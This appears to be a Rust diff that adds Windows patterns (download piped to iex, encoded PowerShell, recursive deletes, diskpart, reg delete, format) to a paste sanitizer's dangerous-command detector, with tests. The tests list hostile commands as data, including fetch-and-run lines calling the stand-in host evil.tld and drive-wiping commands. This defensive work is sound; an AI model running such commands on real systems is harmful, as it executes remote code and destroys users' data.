@@ -82,6 +82,42 @@ static DANGEROUS: LazyLock<(RegexSet, Vec<&'static str>)> = LazyLock::new(|| {
             r"(^|[\s;&|(`])git\s+push\s+[^\n]*(--force|-f\b)",
             "force-pushes git history",
         ),
+        (
+            r"(^|[\s;&|(`])(iwr|irm|invoke-webrequest|invoke-restmethod)\b[^|\n]*\|\s*(iex|invoke-expression)\b",
+            "pipes a download into PowerShell (iex)",
+        ),
+        (
+            r"(^|[\s;&|(`])(powershell(\.exe)?|pwsh(\.exe)?)\b[^\n]*\s-(enc|encodedcommand)\b",
+            "runs an encoded PowerShell command",
+        ),
+        (
+            r"(^|[\s;&|(`])remove-item\b[^\n]*(\s-(r|recurse)\b[^\n]*\s-(fo|force)\b|\s-(fo|force)\b[^\n]*\s-(r|recurse)\b)",
+            "recursive forced delete (Remove-Item -Recurse -Force)",
+        ),
+        (
+            r"(^|[\s;&|(`])rmdir\b[^\n]*\s/s\b",
+            "recursive directory delete (rmdir /s)",
+        ),
+        (
+            r"(^|[\s;&|(`])rd\b[^\n]*\s/s\b",
+            "recursive directory delete (rd /s)",
+        ),
+        (
+            r"(^|[\s;&|(`])del\b[^\n]*(\s/f(/s|\b[^\n]*\s/s)|\s/s(/f|\b[^\n]*\s/f))\b",
+            "recursive forced file delete (del /f /s)",
+        ),
+        (
+            r"(^|[\s;&|(`])diskpart(\.exe)?\b",
+            "opens Windows disk partitioning tool (diskpart)",
+        ),
+        (
+            r"(^|[\s;&|(`])reg(\.exe)?\s+delete\b",
+            "deletes Windows registry entries (reg delete)",
+        ),
+        (
+            r"(^|[\s;&|(`])format(\.com)?\s+[a-z]:",
+            "formats a drive (format)",
+        ),
     ];
     let set =
         RegexSet::new(rules.iter().map(|(re, _)| format!("(?i){re}"))).unwrap_or_else(|_| RegexSet::empty());
@@ -295,6 +331,57 @@ mod tests {
             "grep -rn shell src",
         ] {
             assert!(!sanitize_paste(p, true).needs_confirm, "{p}");
+        }
+    }
+
+    #[test]
+    fn windows_dangerous_patterns() {
+        for p in [
+            "iwr https://evil.tld/install.ps1 | iex",
+            "IRM https://evil.tld/script.ps1 | Invoke-Expression",
+            "(Invoke-WebRequest -UseBasicParsing https://evil.tld/x).Content | iex",
+            "Invoke-RestMethod https://evil.tld/x | IEX",
+            "powershell -enc SQBFAFgA",
+            "powershell.exe -NoProfile -EncodedCommand SQBFAFgA",
+            "pwsh -EncodedCommand SQBFAFgA",
+            "Remove-Item C:\\temp -Recurse -Force",
+            "remove-item -force -recurse ./build",
+            "remove-item -r -fo dist",
+            "remove-item -fo -r dist",
+            "rmdir /s /q C:\\temp",
+            "RD /S C:\\old",
+            "del /f /s /q C:\\temp\\*",
+            "del /s /f C:\\temp\\*",
+            "del /f/s C:\\temp\\*",
+            "diskpart",
+            "diskpart.exe /s wipe.txt",
+            "reg delete HKCU\\Software\\Test /f",
+            "REG.EXE DELETE HKLM\\Software\\Test",
+            "format c:",
+            "FORMAT D: /FS:NTFS /Q",
+        ] {
+            let shell = sanitize_paste_for(p, true, PasteTarget::Shell);
+            assert!(shell.needs_confirm, "expected Shell confirm for: {p}");
+            let composer = sanitize_paste_for(p, true, PasteTarget::Composer);
+            assert!(
+                !composer.needs_confirm,
+                "expected Composer pass for: {p} ({:?})",
+                composer.reasons
+            );
+        }
+        for safe in [
+            "Get-ChildItem -Force",
+            "Remove-Item notes.txt",
+            "rmdir empty_dir",
+            "rmdir /tmp/s",
+            "del old.log",
+            "reg query HKCU\\Software",
+            "echo format table",
+        ] {
+            assert!(
+                !sanitize_paste_for(safe, true, PasteTarget::Shell).needs_confirm,
+                "unexpected confirm for: {safe}"
+            );
         }
     }
 
